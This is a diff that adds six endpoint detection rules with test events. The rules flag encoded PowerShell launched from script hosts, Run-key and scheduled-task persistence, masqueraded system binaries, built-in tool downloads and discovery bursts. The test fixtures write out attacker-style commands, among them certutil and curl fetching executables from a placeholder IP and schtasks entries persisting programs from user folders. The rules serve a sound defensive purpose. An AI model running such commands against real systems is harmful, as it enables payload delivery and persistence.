@@ -1,0 +1,167 @@
+version: 3
+hives:
+  dr-general:
+    edr-001-script-host-encoded-powershell:
+      data:
+        detect:
+          event: NEW_PROCESS
+          op: and
+          rules:
+            - {op: matches, path: event/PARENT/FILE_PATH, re: '(?i)\\(wscript|cscript|mshta|winword|excel|powerpnt|outlook)\.exe$'}
+            - {op: matches, path: event/FILE_PATH, re: '(?i)\\(powershell|pwsh)\.exe$'}
+            - {op: matches, path: event/COMMAND_LINE, re: '(?i)\s[-/]e[a-z]*\s+["\x27]?[a-z0-9+/=]{20,}'}
+        respond:
+          - action: report
+            name: EDR-001 Script host or Office started encoded PowerShell
+            priority: 4
+            metadata: {mitre: 'T1059.001, T1059.005', severity: high}
+        tests:
+          match:
+            - - event: {FILE_PATH: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', COMMAND_LINE: 'powershell.exe -NoProfile -enc QQBkAGQALQBDAG8AbgB0AGUAbgB0AA==', PARENT: {FILE_PATH: 'C:\Windows\System32\wscript.exe'}}
+                routing: {event_type: NEW_PROCESS}
+            - - event: {FILE_PATH: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', COMMAND_LINE: 'powershell.exe -EncodedCommand "QQBkAGQALQBDAG8AbgB0AGUAbgB0AA=="', PARENT: {FILE_PATH: 'C:\Windows\System32\cscript.exe'}}
+                routing: {event_type: NEW_PROCESS}
+          non_match:
+            - - event: {FILE_PATH: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', COMMAND_LINE: 'powershell.exe -ExecutionPolicy RemoteSigned -File C:\Scripts\a.ps1', PARENT: {FILE_PATH: 'C:\Windows\System32\wscript.exe'}}
+                routing: {event_type: NEW_PROCESS}
+      usr_mtd: {enabled: true, tags: [edr-lab]}
+    edr-002-run-key-by-script-or-user-path:
+      data:
+        detect:
+          event: FIM_HIT
+          op: and
+          rules:
+            - {op: matches, path: event/REGISTRY_KEY, re: '(?i)\\currentversion\\run(once)?(\\|$)'}
+            - {op: is, path: event/ACTION, value: removed, not: true}
+            - op: or
+              rules:
+                - {op: matches, path: event/PROCESS/FILE_PATH, re: '(?i)\\(powershell|pwsh|cmd|reg|wscript|cscript|mshta|rundll32|regsvr32|python)\.exe$'}
+                - {op: matches, path: event/PROCESS/FILE_PATH, re: '(?i)\\(appdata|temp|downloads|programdata|users\\public)\\'}
+        respond:
+          - action: report
+            name: EDR-002 Run key changed by a script tool or a program in a user folder
+            priority: 3
+            metadata: {mitre: T1547.001, severity: medium}
+        tests:
+          match:
+            - - event: {REGISTRY_KEY: '\REGISTRY\USER\S-1-5-21-1\Software\Microsoft\Windows\CurrentVersion\Run\X', ACTION: modified, PROCESS: {FILE_PATH: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'}}
+                routing: {event_type: FIM_HIT}
+            - - event: {REGISTRY_KEY: '\REGISTRY\USER\S-1-5-21-1\Software\Microsoft\Windows\CurrentVersion\Run\X', ACTION: added, PROCESS: {FILE_PATH: 'C:\ProgramData\x\a.exe'}}
+                routing: {event_type: FIM_HIT}
+          non_match:
+            - - event: {REGISTRY_KEY: '\REGISTRY\USER\S-1-5-21-1\Software\Microsoft\Windows\CurrentVersion\Run\X', ACTION: modified, PROCESS: {FILE_PATH: 'C:\Program Files\App\setup.exe'}}
+                routing: {event_type: FIM_HIT}
+            - - event: {REGISTRY_KEY: '\REGISTRY\USER\S-1-5-21-1\Software\Microsoft\Windows\CurrentVersion\Run\X', ACTION: removed, PROCESS: {FILE_PATH: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'}}
+                routing: {event_type: FIM_HIT}
+      usr_mtd: {enabled: true, tags: [edr-lab]}
+    edr-003-scheduled-task-user-path:
+      data:
+        detect:
+          event: NEW_PROCESS
+          op: and
+          rules:
+            - {op: matches, path: event/FILE_PATH, re: '(?i)\\schtasks\.exe$'}
+            - {op: matches, path: event/COMMAND_LINE, re: '(?i)\s/(create|change)\b'}
+            - {op: matches, path: event/COMMAND_LINE, re: '(?i)(\\(appdata|temp|downloads|programdata|users\\public)\\|%(temp|tmp|appdata|localappdata|programdata|public)%)'}
+        respond:
+          - action: report
+            name: EDR-003 Scheduled task runs from a user-writable folder
+            priority: 3
+            metadata: {mitre: T1053.005, severity: medium}
+        tests:
+          match:
+            - - event: {FILE_PATH: 'C:\Windows\System32\schtasks.exe', COMMAND_LINE: 'schtasks /Create /tn Upd /tr C:\Users\Public\a.exe /sc onlogon'}
+                routing: {event_type: NEW_PROCESS}
+            - - event: {FILE_PATH: 'C:\Windows\System32\schtasks.exe', COMMAND_LINE: 'schtasks /create /tn Upd /tr C:\ProgramData\a.exe /sc onlogon'}
+                routing: {event_type: NEW_PROCESS}
+            - - event: {FILE_PATH: 'C:\Windows\System32\schtasks.exe', COMMAND_LINE: 'schtasks /create /tn Upd /tr %TEMP%\a.exe /sc onlogon'}
+                routing: {event_type: NEW_PROCESS}
+          non_match:
+            - - event: {FILE_PATH: 'C:\Windows\System32\schtasks.exe', COMMAND_LINE: 'schtasks /query /fo LIST'}
+                routing: {event_type: NEW_PROCESS}
+            - - event: {FILE_PATH: 'C:\Windows\System32\schtasks.exe', COMMAND_LINE: 'schtasks /create /tn Clean /tr C:\Windows\System32\cleanmgr.exe /sc weekly'}
+                routing: {event_type: NEW_PROCESS}
+      usr_mtd: {enabled: true, tags: [edr-lab]}
+    edr-004-system-name-wrong-folder:
+      data:
+        detect:
+          event: NEW_PROCESS
+          op: and
+          rules:
+            - {op: matches, path: event/FILE_PATH, re: '(?i)\\(svchost|lsass|services|csrss|smss|wininit|winlogon|spoolsv|taskhostw|dllhost|conhost|runtimebroker)\.exe$'}
+            - {op: matches, path: event/FILE_PATH, re: '(?i)^(c:\\windows|\\device\\harddiskvolume\d+\\windows|\\systemroot|%systemroot%)\\((system32|syswow64)\\[^\\]+$|winsxs\\)', not: true}
+        respond:
+          - action: report
+            name: EDR-004 Windows process name running from the wrong folder
+            priority: 4
+            metadata: {mitre: T1036.005, severity: high}
+        tests:
+          match:
+            - - event: {FILE_PATH: 'C:\Users\Public\lsass.exe', COMMAND_LINE: 'lsass.exe'}
+                routing: {event_type: NEW_PROCESS}
+            - - event: {FILE_PATH: 'C:\System32\svchost.exe', COMMAND_LINE: 'svchost.exe'}
+                routing: {event_type: NEW_PROCESS}
+            - - event: {FILE_PATH: 'C:\Windows\System32\Tasks\svchost.exe', COMMAND_LINE: 'svchost.exe'}
+                routing: {event_type: NEW_PROCESS}
+          non_match:
+            - - event: {FILE_PATH: 'C:\Windows\System32\svchost.exe', COMMAND_LINE: 'svchost.exe -k netsvcs'}
+                routing: {event_type: NEW_PROCESS}
+            - - event: {FILE_PATH: 'C:\Windows\SysWOW64\dllhost.exe', COMMAND_LINE: 'dllhost.exe'}
+                routing: {event_type: NEW_PROCESS}
+            - - event: {FILE_PATH: '\SystemRoot\System32\smss.exe', COMMAND_LINE: 'smss.exe'}
+                routing: {event_type: NEW_PROCESS}
+      usr_mtd: {enabled: true, tags: [edr-lab]}
+    edr-005-built-in-tool-download:
+      data:
+        detect:
+          event: NEW_PROCESS
+          op: or
+          rules:
+            - op: and
+              rules:
+                - {op: matches, path: event/FILE_PATH, re: '(?i)\\certutil\.exe$'}
+                - {op: matches, path: event/COMMAND_LINE, re: '(?i)[-/](urlcache|verifyctl)\b.*https?://'}
+            - op: and
+              rules:
+                - {op: matches, path: event/FILE_PATH, re: '(?i)\\(curl|bitsadmin)\.exe$'}
+                - {op: matches, path: event/COMMAND_LINE, re: '(?i)https?://'}
+                - {op: matches, path: event/COMMAND_LINE, re: '(?i)(\\(appdata|temp|downloads|programdata|users\\public)\\[^"]*|https?://[^\s"/]+/[^\s"]*)\.(exe|dll|ps1|vbs|js|hta|bat|cmd|scr|msi)\b'}
+        respond:
+          - action: report
+            name: EDR-005 Built-in tool downloaded a program or script
+            priority: 3
+            metadata: {mitre: T1105, severity: medium}
+        tests:
+          match:
+            - - event: {FILE_PATH: 'C:\Windows\System32\certutil.exe', COMMAND_LINE: 'certutil -urlcache -split -f http://192.0.2.10/a.txt a.txt'}
+                routing: {event_type: NEW_PROCESS}
+            - - event: {FILE_PATH: 'C:\Windows\System32\curl.exe', COMMAND_LINE: 'curl.exe -o C:\Users\a\AppData\Local\Temp\x.ps1 http://192.0.2.10/x'}
+                routing: {event_type: NEW_PROCESS}
+            - - event: {FILE_PATH: 'C:\Windows\System32\curl.exe', COMMAND_LINE: 'curl.exe -O http://192.0.2.10/x.exe'}
+                routing: {event_type: NEW_PROCESS}
+          non_match:
+            - - event: {FILE_PATH: 'C:\Windows\System32\certutil.exe', COMMAND_LINE: 'certutil -hashfile C:\a.txt SHA256'}
+                routing: {event_type: NEW_PROCESS}
+            - - event: {FILE_PATH: 'C:\Windows\System32\curl.exe', COMMAND_LINE: '"C:\Windows\System32\curl.exe" -o C:\Users\a\AppData\Local\Temp\r.txt http://192.0.2.10/r.txt'}
+                routing: {event_type: NEW_PROCESS}
+      usr_mtd: {enabled: true, tags: [edr-lab]}
+    edr-006-discovery-burst:
+      data:
+        detect:
+          event: NEW_PROCESS
+          op: matches
+          path: event/FILE_PATH
+          re: '(?i)\\(cmd|powershell|pwsh|wscript|cscript|mshta)\.exe$'
+          with child:
+            event: NEW_PROCESS
+            op: matches
+            path: event/FILE_PATH
+            re: '(?i)\\(whoami|net|ipconfig|nltest|systeminfo|tasklist|quser|arp|route|netstat|dsquery)\.exe$'
+            count: 4
+            within: 60
+        respond:
+          - action: report
+            name: EDR-006 Burst of discovery commands from one parent
+            priority: 3
+            metadata: {mitre: 'T1087, T1069, T1082, T1016, T1033, T1018', severity: medium}
+      usr_mtd: {enabled: true, tags: [edr-lab]}
